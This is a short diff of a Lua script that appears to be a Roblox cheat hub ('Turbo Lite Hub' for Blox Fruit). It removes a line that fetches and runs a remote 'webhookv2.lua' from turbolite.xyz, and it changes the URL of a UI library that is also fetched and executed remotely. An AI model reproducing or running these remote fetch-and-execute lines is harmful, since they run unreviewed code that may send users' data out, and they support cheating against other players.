@@ -1,5 +1,3 @@
-loadstring(game:HttpGet("https://turbolite.xyz/script/webhookv2.lua"))()
-
 -- Cache all services at start for better performance
 local Services = setmetatable({}, {
     __index = function(self, serviceName)
@@ -2305,7 +2303,7 @@ QuestNeta = function()
 			[6] = PosQ,
 		};
 	end;
-	local Library = loadstring(game:HttpGet("https://raw.githubusercontent.com/TurboLite/Script/refs/heads/main/xRedzLib.lua"))():MakeWindow({
+	local Library = loadstring(game:HttpGet("https://raw.githubusercontent.com/AnhDangNhoEm/UiRedz/refs/heads/main/RedzUiV.txt"))():MakeWindow({
     Title = "Turbo Lite Hub",
     SubTitle = "UI V2 | Blox Fruit",
     SaveFolder = "turbolite.json"
